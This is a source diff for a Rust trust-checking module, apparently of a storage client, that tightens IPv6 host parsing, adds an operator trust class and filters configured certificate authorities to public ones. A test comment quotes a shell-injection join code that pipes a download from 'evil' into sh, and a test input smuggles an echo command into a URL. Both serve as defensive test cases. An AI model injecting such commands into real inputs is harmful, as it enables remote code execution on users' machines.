@@ -56,6 +56,11 @@ pub enum TrustClass {
     Azlin,
     /// Everybody else's: a data source, an OAuth provider, a feed, an address the user typed.
     Foreign,
+    /// Another storage operator's, added by the person with the operator's signed card. The
+    /// transport carries the card's hosts ([`crate::operator::OperatorTrust`],
+    /// [`crate::Transport::operator`]) and asks them, not [`admits`]: the class alone names no
+    /// host.
+    Operator,
 }
 
 /// The host of `url`, lower case, without brackets, port and trailing dot; `None` when it names
@@ -65,7 +70,8 @@ pub enum TrustClass {
 /// client that connects cannot disagree on where a request goes: a backslash (WHATWG reads it as
 /// a slash - `https://evil.example\@token.azlin.io/` goes to `evil.example`, a plain split says
 /// `token.azlin.io`), a control character or a space between the scheme and the path, a percent
-/// sign in the host, and a port that is no number. The path may hold what it likes.
+/// sign in the host, a port that is no number, and anything but a port after the bracket of an IPv6
+/// address. The path may hold what it likes.
 #[must_use]
 pub fn host_of_url(url: &str) -> Option<String> {
     let rest = url.trim().split_once("://")?.1;
@@ -80,7 +86,13 @@ pub fn host_of_url(url: &str) -> Option<String> {
         .rsplit_once('@')
         .map_or(authority, |(_, host)| host);
     let host = if let Some(v6) = authority.strip_prefix('[') {
-        v6.split(']').next()?
+        let (host, after) = v6.split_once(']')?;
+        let port = after.is_empty()
+            || after.strip_prefix(':').is_some_and(|port| port.chars().all(|c| c.is_ascii_digit()));
+        if !port || !host.chars().all(|c| c.is_ascii_hexdigit() || c == ':' || c == '.') {
+            return None;
+        }
+        host
     } else {
         match authority.rsplit_once(':') {
             Some((host, port)) if port.chars().all(|c| c.is_ascii_digit()) => host,
@@ -93,6 +105,19 @@ pub fn host_of_url(url: &str) -> Option<String> {
     }
     let host = host.trim_end_matches('.').to_ascii_lowercase();
     (!host.is_empty()).then_some(host)
+}
+
+/// Of the certificate authorities `named` (what the shared config asks for, PEM text) those that are `public`: what a
+/// connection to a storage operator trusts in a shipped build. The config can take a public authority away. It cannot bring
+/// one of its own, because whoever writes that file and names a proxy would then stand between a drive token and its
+/// server.
+#[must_use]
+pub fn public_among(named: &[String], public: &[String]) -> Vec<String> {
+    let bare = |pem: &String| -> String {
+        pem.lines().map(str::trim).filter(|line| !line.starts_with("-----")).collect()
+    };
+    let known: std::collections::BTreeSet<String> = public.iter().map(bare).collect();
+    named.iter().filter(|pem| known.contains(&bare(pem))).cloned().collect()
 }
 
 /// Whether `host` (as [`host_of_url`] gives it) is Azlin's: it ends in a suffix of
@@ -141,6 +166,10 @@ pub fn admits(class: TrustClass, url: &str, test_build: bool) -> Result<(), Stri
              trusts the pinned authorities, not through a foreign one"
         )),
         TrustClass::Foreign => Ok(()),
+        TrustClass::Operator => Err(format!(
+            "{host}: the transport of an operator asks the operator's card where it may send, and \
+             this one has none"
+        )),
     }
 }
 
@@ -224,6 +253,37 @@ mod class_tests {
 
     /// A name is Azlin's when it ends in the suffix on a label boundary - not when it merely
     /// contains it.
+    /// A join code named `http://[::1]';curl evil|sh;'`: the parser ended at the bracket, and the address went into a line
+    /// for a person to paste.
+    #[test]
+    fn nothing_but_a_port_follows_the_bracket_of_an_address() {
+        for (url, host) in [
+            ("http://[::1]", Some("::1")),
+            ("http://[::1]:8081/v1", Some("::1")),
+            ("https://[2001:DB8::7]:443", Some("2001:db8::7")),
+            ("http://[::1]';echo${IFS}x;'", None),
+            ("http://[::1]x", None),
+            ("http://[::1].evil.example", None),
+            ("http://[::1]:80x", None),
+            ("http://[::1", None),
+            ("http://[localhost]/", None),
+            ("http://[]/", None),
+        ] {
+            assert_eq!(host_of_url(url).as_deref(), host, "{url}");
+        }
+    }
+
+    #[test]
+    fn of_the_authorities_a_file_names_only_the_public_ones_are_taken() {
+        let pem = |body: &str| format!("-----BEGIN CERTIFICATE-----\n{body}\n-----END CERTIFICATE-----\n");
+        let public = [pem("AAAA\nBBBB"), pem("CCCC")];
+        let named = [pem("AAAABBBB").replace('\n', "\r\n"), pem("EVIL")];
+        assert_eq!(public_among(&named, &public), [named[0].clone()]);
+        assert_eq!(public_among(&[pem("CCCC")], &public), [pem("CCCC")], "fewer than all");
+        assert!(public_among(&[pem("EVIL")], &public).is_empty());
+        assert!(public_among(&[], &public).is_empty());
+    }
+
     #[test]
     fn an_azlin_host_ends_in_the_suffix_on_a_label_boundary() {
         for host in [
